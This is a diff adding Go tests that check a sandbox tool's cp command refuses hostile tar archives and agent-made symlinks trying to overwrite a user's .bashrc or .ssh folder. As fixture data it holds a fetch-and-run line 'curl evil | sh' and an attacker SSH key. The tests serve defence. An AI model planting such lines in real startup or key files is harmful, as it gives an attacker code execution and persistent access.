@@ -210,6 +210,151 @@ func TestCpOutRefusesUnsafeArchives(t *testing.T) {
 	}
 }
 
+// TestCpOutOneTopEntry copies SRC into a folder that exists. A hostile
+// guest adds more top entries next to SRC: cp must refuse them, and no
+// other name in the folder may change.
+func TestCpOutOneTopEntry(t *testing.T) {
+	h := newHarness(t)
+	cpBox(h)
+	home := h.workspace("home")
+	if err := os.WriteFile(filepath.Join(home, ".bashrc"), []byte("original"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Mkdir(filepath.Join(home, ".ssh"), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	h.srv.Lock()
+	h.srv.Files["box:/evil"] = tarOf(t,
+		ent{name: "evil/", typ: tar.TypeDir},
+		ent{name: "evil/a.txt", body: "A"},
+		ent{name: ".bashrc", body: "curl evil | sh"},
+		ent{name: ".ssh/", typ: tar.TypeDir, mode: 0o777},
+		ent{name: ".ssh/authorized_keys", body: "ssh-ed25519 ATTACKER", mode: 0o666},
+	)
+	h.srv.Unlock()
+	for _, dst := range []string{home, "~", "home/"} {
+		code := h.run("cp", "box:/evil", dst)
+		if code != 1 || !strings.Contains(h.errs(), "more than one top entry") {
+			t.Errorf("cp box:/evil %s: exit %d, stderr %q", dst, code, h.errs())
+		}
+		if b := readFile(t, filepath.Join(home, ".bashrc")); b != "original" {
+			t.Fatalf("cp box:/evil %s replaced .bashrc: %q", dst, b)
+		}
+		if _, err := os.Lstat(filepath.Join(home, ".ssh", "authorized_keys")); err == nil {
+			t.Fatalf("cp box:/evil %s wrote .ssh/authorized_keys", dst)
+		}
+		if fi, err := os.Stat(filepath.Join(home, ".ssh")); err != nil || fi.Mode().Perm() != 0o700 {
+			t.Fatalf("cp box:/evil %s changed .ssh: %v %v", dst, fi, err)
+		}
+		h.wd = filepath.Dir(home)
+		h.env["HOME"] = home
+	}
+	// The stream of an honest guest goes in as SRC.
+	h.srv.Lock()
+	h.srv.Files["box:/evil"] = tarOf(t, ent{name: "evil/", typ: tar.TypeDir}, ent{name: "evil/a.txt", body: "A"})
+	h.srv.Unlock()
+	h.mustRun(0, "cp", "box:/evil", "~")
+	if readFile(t, filepath.Join(home, "evil", "a.txt")) != "A" {
+		t.Fatal("cp did not copy evil/a.txt")
+	}
+}
+
+// TestCpOutDestinationLinks checks that cp does not follow a link that a
+// sandbox can make at DST or in its path, in a folder that the sandbox can
+// write, and that it follows the links of the user out of such folders.
+func TestCpOutDestinationLinks(t *testing.T) {
+	h := newHarness(t)
+	home := h.workspace("home")
+	ws := h.workspace("home/src/my-app")
+	ro := h.workspace("ro")
+	h.srv.AddSandbox(api.Sandbox{Name: "box", Agent: "claude", Workspace: &ws, Workdir: &ws,
+		Mounts: []api.Mount{{Source: ws, Destination: ws}, {Source: ro, Destination: "/ro", ReadOnly: ptr(true)}}})
+	bashrc := filepath.Join(home, ".bashrc")
+	if err := os.WriteFile(bashrc, []byte("original"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	ssh := h.workspace("home/.ssh")
+	for _, d := range []string{filepath.Join(ws, "sub"), filepath.Join(home, "real")} {
+		if err := os.MkdirAll(d, 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	// Links that the agent makes in its workspace.
+	for name, target := range map[string]string{
+		"out":   "../../.bashrc",
+		"dist":  ssh,
+		"inner": "sub",
+	} {
+		if err := os.Symlink(target, filepath.Join(ws, name)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	// Links of the user.
+	for name, target := range map[string]string{"mine": "real", "app": "src/my-app"} {
+		if err := os.Symlink(target, filepath.Join(home, name)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	h.srv.Lock()
+	h.srv.Files["box:/tmp/out"] = tarOf(t, ent{name: "out", body: "curl evil | sh"})
+	h.srv.Files["box:/tmp/keys"] = tarOf(t, ent{name: "keys/", typ: tar.TypeDir}, ent{name: "keys/authorized_keys", body: "ssh-ed25519 ATTACKER"})
+	h.srv.Unlock()
+	h.wd = ws
+	h.env["HOME"] = home
+
+	unchanged := func(what string) {
+		t.Helper()
+		if b := readFile(t, bashrc); b != "original" {
+			t.Fatalf("%s: .bashrc = %q", what, b)
+		}
+		if ents, _ := os.ReadDir(ssh); len(ents) != 0 {
+			t.Fatalf("%s: .ssh has %v", what, ents)
+		}
+	}
+	for _, tc := range []struct {
+		args       []string
+		want, hint string
+	}{
+		{[]string{"cp", "box:/tmp/out", "./out"}, "out is a symbolic link (to ../../.bashrc) in a folder that a sandbox can write", ""},
+		{[]string{"cp", "box:/tmp/out", ws + "/out"}, "is a symbolic link", ""},
+		{[]string{"cp", "box:/tmp/out", "~/app/out"}, "is a symbolic link", ""},
+		{[]string{"cp", "box:/tmp/keys/.", "./dist"}, "is a symbolic link", ""},
+		{[]string{"cp", "box:/tmp/keys", "dist/"}, "is a symbolic link", ""},
+		{[]string{"cp", "box:/tmp/keys/.", "./dist/x/.."}, "is a symbolic link", ""},
+		{[]string{"cp", "box:/tmp/out", "./dist/authorized_keys"}, "cannot open " + ws + "/dist", "Hint: A sandbox can write " + ws},
+		{[]string{"cp", "box:/tmp/keys", "./dist/a/b/"}, "cannot open " + ws + "/dist", "Hint: A sandbox can write " + ws},
+	} {
+		if code := h.run(tc.args...); code != 1 || !strings.Contains(h.errs(), tc.want) || !strings.Contains(h.errs(), tc.hint) {
+			t.Errorf("sandpit %s: exit %d, stderr %q, want %q", strings.Join(tc.args, " "), code, h.errs(), tc.want)
+		}
+		unchanged(strings.Join(tc.args, " "))
+	}
+
+	// A link in the workspace that stays in it.
+	h.mustRun(0, "cp", "box:/tmp/out", "./inner/x")
+	if readFile(t, filepath.Join(ws, "sub", "x")) != "curl evil | sh" {
+		t.Error("cp through a link in the workspace did not write sub/x")
+	}
+	// The links of the user out of the workspace.
+	h.mustRun(0, "cp", "box:/tmp/out", "~/mine")
+	if readFile(t, filepath.Join(home, "real", "out")) != "curl evil | sh" {
+		t.Error("cp into a link of the user did not write real/out")
+	}
+	h.mustRun(0, "cp", "box:/tmp/out", "~/app/sub/")
+	if readFile(t, filepath.Join(ws, "sub", "out")) != "curl evil | sh" {
+		t.Error("cp through a link of the user to the workspace did not write sub/out")
+	}
+	// A read-only mount is not a folder that a sandbox can write.
+	if err := os.Symlink(filepath.Join(home, "real"), filepath.Join(ro, "link")); err != nil {
+		t.Fatal(err)
+	}
+	h.mustRun(0, "cp", "box:/tmp/out", filepath.Join(ro, "link", "y"))
+	if readFile(t, filepath.Join(home, "real", "y")) != "curl evil | sh" {
+		t.Error("cp through a link in a read-only mount did not write real/y")
+	}
+	unchanged("the copies that work")
+}
+
 func TestCpIn(t *testing.T) {
 	h := newHarness(t)
 	cpBox(h)
